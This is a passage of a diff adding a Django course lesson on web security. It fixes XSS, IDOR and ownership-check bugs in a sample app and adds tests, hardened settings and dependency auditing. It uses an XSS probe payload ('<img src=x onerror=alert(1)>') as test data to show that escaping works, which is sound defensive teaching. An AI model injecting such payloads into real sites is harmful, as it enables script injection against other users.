+      <button type="button" class="quiz__opt" data-opt="d">Switching the database user to one with fewer privileges</button>
+    </div>
+    <p class="quiz__explain">Bound parameters are sent separately from the statement, so a value can never alter the parse tree. Manual quote escaping misses encodings and numeric contexts; transactions affect atomicity, not injection; least-privilege database users limit damage but do not stop the injection.</p>
+  </div>
+</section>
+
+<section class="exercises">
+  <h2>Exercises</h2>
+
+  <div class="tier tier--warm">
+    <p class="tier__label">Warm-up <span>10–15 min</span></p>
+    <p>Run <code>grep -rn "|safe\|mark_safe\|csrf_exempt\|raw(" templates catalog accounts</code> in CampusHub. For every hit, write one line stating who controls the value and whether the hit is safe. You are allowed to conclude "safe, because the value is a constant in a template" — that is a real answer, and knowing the difference is the skill.</p>
+  </div>
+
+  <div class="tier tier--core">
+    <p class="tier__label">Core <span>30–45 min</span></p>
+    <p>Write three tests in <code>tests/test_security.py</code>: student A cannot cancel student B's enrolment (expect 404), a description containing a script tag is escaped in the detail page (expect the escaped text, not the element), and a non-owner lecturer cannot open another lecturer's update page (expect 404). Run them against the fixed code, then revert one fix and watch the matching test fail. A security test that cannot fail is decoration.</p>
+  </div>
+
+  <div class="tier tier--stretch">
+    <p class="tier__label">Stretch <span>1–2 h</span></p>
+    <p>Add a Content-Security-Policy without a third-party package: a small middleware that sets <code>default-src 'self'; img-src 'self' data:; script-src 'self'; style-src 'self'; frame-ancestors 'none'</code>, then move every inline script and style in your templates into <code>static/</code> until the console is clean. Write up what broke and why, and put the result in <code>docs/security-review.md</code>. This is the exercise that teaches how much inline JavaScript a real CSP forbids.</p>
+  </div>
+</section>
+
+<section class="build">
+  <h2>Build along: CampusHub v1.2</h2>
+  <p class="build__tag">campus_hub → catalog/views.py, catalog/templates/catalog/course_detail.html, campus_hub/settings/production.py, tests/test_security.py, docs/security-review.md, .github/workflows/security.yml</p>
+
+  <p>This release fixes three defects and adds the controls that keep them from coming back. Work in order; each step ends with a verification you can see. Paths below use <code>campus_hub/settings/</code> for the settings package created in Chapter 11 — if yours is named <code>config</code>, the module contents are identical.</p>
+
+  <div class="codewalk">
+    <p class="codewalk__title">Hardening release</p>
+
+    <div class="step">
+      <p class="step__title"><span class="step__n">1</span> Fix the XSS: remove <code>|safe</code></p>
+      <p>Replace the description block in <code>course_detail.html</code> with the escaped, line-preserving version. Nothing else in that template changes.</p>
+      <div class="code" data-file="catalog/templates/catalog/course_detail.html" data-lang="html">
+<pre><code class="language-html">&lt;div class="description"&gt;
+  {{ course.description|linebreaks }}
+&lt;/div&gt;
+</code></pre>
+      </div>
+      <p>Verify: open a course in the admin, set the description to <code>&lt;img src=x onerror=alert(1)&gt;</code>, save, reload the detail page. The page must show the literal text, and the browser console must show no error. Then put the real description back.</p>
+    </div>
+
+    <div class="step">
+      <p class="step__title"><span class="step__n">2</span> Fix the IDOR on cancellation</p>
+      <p>If v1.1 does not have a cancellation view, add the fixed version — never ship the vulnerable one. If it does, replace the queryset line.</p>
+      <div class="code" data-file="catalog/views.py" data-lang="python">
+<pre><code class="language-python">from django.contrib import messages
+from django.contrib.auth.decorators import login_required
+from django.shortcuts import get_object_or_404, redirect
+from django.views.decorators.http import require_POST
+
+from .models import Enrollment
+
+
+@login_required
+@require_POST
+def enrollment_cancel(request, pk):
+    enrollment = get_object_or_404(Enrollment, pk=pk, student=request.user)
+    enrollment.delete()
+    messages.success(request, "Enrolment cancelled.")
+    return redirect("accounts:dashboard")
+</code></pre>
+      </div>
+      <p>Add the route next to the existing enrolment paths:</p>
+      <div class="code" data-file="catalog/urls.py" data-lang="python">
+<pre><code class="language-python">path(
+    "enrollments/&lt;int:pk&gt;/cancel/",
+    views.enrollment_cancel,
+    name="enrollment_cancel",
+),
+</code></pre>
+      </div>
+    </div>
+
+    <div class="step">
+      <p class="step__title"><span class="step__n">3</span> Fix the missing ownership check</p>
+      <p>Scope <code>CourseUpdateView</code> so a lecturer can only reach their own courses. Replace the class; keep the imports your file already has, and make sure <code>from django.urls import reverse</code> is present, because <code>get_success_url</code> now calls it.</p>
+      <div class="code" data-file="catalog/views.py" data-lang="python">
+<pre><code class="language-python">class CourseUpdateView(LoginRequiredMixin, LecturerRequiredMixin, UpdateView):
+    model = Course
+    form_class = CourseForm
+    template_name = "catalog/course_form.html"
+
+    def get_queryset(self):
+        qs = super().get_queryset()
+        if self.request.user.role == "admin":
+            return qs
+        return qs.filter(lecturer=self.request.user)
+
+    def get_success_url(self):
+        return reverse("catalog:course_detail", kwargs={"slug": self.object.slug})
+</code></pre>
+      </div>
+      <p>The same scoping belongs on any lecturer-facing delete or publish view you added in Chapter 9. Search for <code>model = Course</code> and check each one.</p>
+    </div>
+
+    <div class="step">
+      <p class="step__title"><span class="step__n">4</span> Make the tests enforce it</p>
+      <p>These four tests fail against v1.1 and pass against v1.2. That property is the point.</p>
+      <div class="code" data-file="tests/test_security.py" data-lang="python">
+<pre><code class="language-python">import pytest
+from django.urls import reverse
+
+from catalog.models import Course, Enrollment
+
+
+@pytest.mark.django_db
+def test_student_cannot_cancel_another_students_enrollment(client, student, other_student, course):
+    enrollment = Enrollment.objects.create(student=other_student, course=course)
+    client.force_login(student)
+
+    response = client.post(reverse("catalog:enrollment_cancel", args=[enrollment.pk]))
+
+    assert response.status_code == 404
+    assert Enrollment.objects.filter(pk=enrollment.pk).exists()
+
+
+@pytest.mark.django_db
+def test_description_is_escaped_on_detail_page(client, course):
+    course.description = "&lt;img src=x onerror=alert(1)&gt;"
+    course.save(update_fields=["description"])
+
+    response = client.get(course.get_absolute_url())
+
+    assert response.status_code == 200
+    assert b"&amp;lt;img" in response.content
+    assert b"&lt;img src=x" not in response.content
+
+
+@pytest.mark.django_db
+def test_lecturer_cannot_edit_another_lecturers_course(client, lecturer, other_lecturer, course):
+    course.lecturer = other_lecturer
+    course.save(update_fields=["lecturer"])
+    client.force_login(lecturer)
+
+    response = client.get(reverse("catalog:course_update", args=[course.slug]))
+
+    assert response.status_code == 404
+
+
+@pytest.mark.django_db
+def test_admin_can_edit_any_course(client, admin_user, course):
+    client.force_login(admin_user)
+
+    response = client.get(reverse("catalog:course_update", args=[course.slug]))
+
+    assert response.status_code == 200
+</code></pre>
+      </div>
+      <p>Run <code>pytest tests/test_security.py -q</code>. Revert step 2's <code>student=request.user</code> and confirm the first test fails; restore it.</p>
+    </div>
+
+    <div class="step">
+      <p class="step__title"><span class="step__n">5</span> Harden production settings and prove it</p>
+      <p>Add the transport and cookie block from earlier in this chapter to the production module. Then run the deploy check against it.</p>
+      <div class="code" data-file="terminal" data-lang="bash">
+<pre><code class="language-bash">DJANGO_SETTINGS_MODULE=campus_hub.settings.production \
+  python manage.py check --deploy --fail-level WARNING
+# System check identified no issues (0 silenced).
+</code></pre>
+      </div>
+      <p>If it complains about <code>ALLOWED_HOSTS</code>, set <code>DJANGO_ALLOWED_HOSTS=campushub.example</code> in the environment for the check. Do not weaken the setting to silence the check.</p>
+    </div>
+
+    <div class="step">
+      <p class="step__title"><span class="step__n">6</span> Write the checklist down and wire the audit</p>
+      <p>Commit the ten-item review from this chapter as <code>docs/security-review.md</code>, with the date and who ran it. Add the <code>security.yml</code> workflow from earlier. Then commit everything.</p>
+      <div class="code" data-file="terminal" data-lang="bash">
+<pre><code class="language-bash">git add -A
+git commit -m "ch12: fix IDOR and XSS, enforce course ownership, harden settings, audit deps"
+</code></pre>
+      </div>
+    </div>
+  </div>
+
+  <p><strong>Definition of done for v1.2:</strong></p>
+  <ul>
+    <li><code>pytest</code> is green, including the four new security tests.</li>
+    <li><code>check --deploy --fail-level WARNING</code> passes with production settings.</li>
+    <li><code>pip-audit -r requirements.txt</code> reports no known vulnerabilities.</li>
+    <li>A script tag in a course description renders as text.</li>
+    <li>Two different students, two different lecturers, and one admin all behave as the tests describe.</li>
+    <li><code>docs/security-review.md</code> exists and every line has been checked, not copied.</li>
+  </ul>
+
+  <p>Chapter 13 assumes this release. Its performance work caches course lists, and caching a page that renders an IDOR just makes the bug faster.</p>
+</section>
+
+<section class="further">
+  <h2>Further reading</h2>
+  <ul>
+    <li><a href="https://owasp.org/Top10/">OWASP Top 10 (2021)</a> — read A01 and A03 twice; they cover most of what you just fixed.</li>
+    <li><a href="https://docs.djangoproject.com/en/5.2/topics/security/">Django docs — Security in Django</a> — the authoritative list of built-in protections and their limits.</li>
+    <li><a href="https://docs.djangoproject.com/en/5.2/howto/deployment/checklist/">Django docs — Deployment checklist</a> — the source of <code>check --deploy</code>, with the reasoning for each item.</li>
+    <li><a href="https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html">OWASP — XSS prevention cheat sheet</a> — context-aware escaping explained properly.</li>
+    <li><a href="https://pypi.org/project/pip-audit/">pip-audit</a> — usage, exit codes, and how to ignore a finding with a reason.</li>
+    <li><a href="https://owasp.org/www-project-application-security-verification-standard/">OWASP ASVS</a> — when you need a real audit standard rather than a checklist.</li>
+  </ul>
+</section>
+
+<footer class="lesson-foot">
+  <p>Self-check: you can explain every item under Learning objectives without notes.</p>
+  <button data-complete="12-security">Mark chapter complete</button>
+</footer>
